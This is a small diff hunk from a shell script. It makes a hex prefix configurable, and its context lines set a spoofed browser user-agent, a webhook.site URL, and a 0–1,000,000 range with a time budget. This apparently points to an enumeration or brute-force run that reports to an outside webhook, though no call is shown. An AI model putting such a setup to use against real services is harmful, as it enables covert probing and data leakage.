@@ -12,7 +12,7 @@ UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Ge
 WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad"
 OUT=/tmp/rvgpass1e; mkdir -p "$OUT"
 IDX="${1:-x}"; START="${2:-0}"; END="${3:-1000000}"
-PFX="6b181c03"
+PFX="${4:-6b181c03}"
 TBUDGET=5400
 TOTAL=$((END - START))
 log(){ echo "[$(date -u +%H:%M:%S)] $*" | tee -a "$OUT/pass1e.log"; }
